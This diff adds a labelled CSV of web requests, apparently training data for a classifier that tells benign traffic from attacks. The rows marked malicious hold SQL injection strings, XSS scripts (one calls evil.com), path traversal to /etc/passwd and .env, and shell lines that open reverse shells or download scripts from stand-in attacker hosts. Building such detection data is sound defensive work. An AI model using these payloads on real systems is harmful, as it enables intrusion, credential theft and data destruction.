@@ -1,0 +1,104 @@
+text,label
+GET /home,0
+GET /about,0
+GET /contact,0
+GET /products?id=10,0
+GET /products?id=25,0
+GET /search?q=shoes,0
+GET /search?q=laptop,0
+POST /login username=user&password=1234,0
+POST /login username=admin&password=admin123,0
+GET /profile/user1,0
+GET /profile/user2,0
+GET /dashboard,0
+GET /cart,0
+GET /checkout,0
+GET /news/latest,0
+GET /blog/post1,0
+GET /blog/post2,0
+GET /api/data,0
+GET /settings,0
+GET /notifications,0
+GET /orders,0
+GET /orders?id=1001,0
+GET /orders?id=1002,0
+GET /wishlist,0
+GET /support,0
+GET /faq,0
+GET /terms,0
+GET /privacy,0
+GET /category/electronics,0
+GET /category/fashion,0
+GET /category/books,0
+GET /item/view?id=501,0
+GET /item/view?id=502,0
+GET /item/view?id=503,0
+GET /user/messages,0
+GET /user/settings,0
+GET /offers,0
+GET /deals,0
+GET /top-products,0
+GET /recent,0
+
+admin' OR 1=1--,1
+' OR '1'='1,1
+" OR "" = ",1
+admin' --,1
+' OR 1=1#,1
+OR 1=1,1
+UNION SELECT username, password FROM users,1
+UNION SELECT * FROM accounts,1
+SELECT * FROM users WHERE id = 1 OR 1=1,1
+SELECT password FROM users,1
+DROP TABLE users;,1
+DROP DATABASE shop;,1
+INSERT INTO users VALUES ('hack','hack'),1
+UPDATE users SET password='123' WHERE username='admin',1
+DELETE FROM users WHERE id=1,1
+SELECT * FROM admin WHERE 'a'='a',1
+admin' OR 'a'='a,1
+' OR 'x'='x,1
+' OR 1=1 LIMIT 1,1
+
+<script>alert('XSS')</script>,1
+<script>alert(1)</script>,1
+<script>document.cookie</script>,1
+<script>window.location='http://hack.com'</script>,1
+<img src=x onerror=alert(1)>,1
+<img src=1 onerror=alert('XSS')>,1
+<svg onload=alert(1)>,1
+<iframe src="javascript:alert(1)"></iframe>,1
+<body onload=alert(1)>,1
+<script>fetch('http://evil.com')</script>,1
+
+../../etc/passwd,1
+../../../../etc/shadow,1
+..\\..\\windows\\system32,1
+../config.php,1
+../../boot.ini,1
+../.env,1
+
+wget http://malicious.com/shell.sh,1
+curl http://badsite.com,1
+bash -i >& /dev/tcp/evil.com/8080 0>&1,1
+nc -e /bin/sh attacker.com 4444,1
+powershell -nop -c "Invoke-WebRequest evil.com",1
+
+GET /login?username=admin' OR 1=1--,1
+GET /search?q=<script>alert(1)</script>,1
+GET /product?id=1 OR 1=1,1
+GET /page?file=../../etc/passwd,1
+POST /login username=admin' --&password=123,1
+POST /comment <script>alert(1)</script>,1
+GET /download?file=../../boot.ini,1
+
+GET /home?page=2,0
+GET /search?q=mobile+phone,0
+POST /feedback message=good+service,0
+GET /item?id=999,0
+GET /user/profile?id=23,0
+POST /api/update name=user,0
+GET /blog?page=3,0
+GET /news?id=45,0
+POST /login username=test&password=test,0
+GET /shop/cart?id=12,0
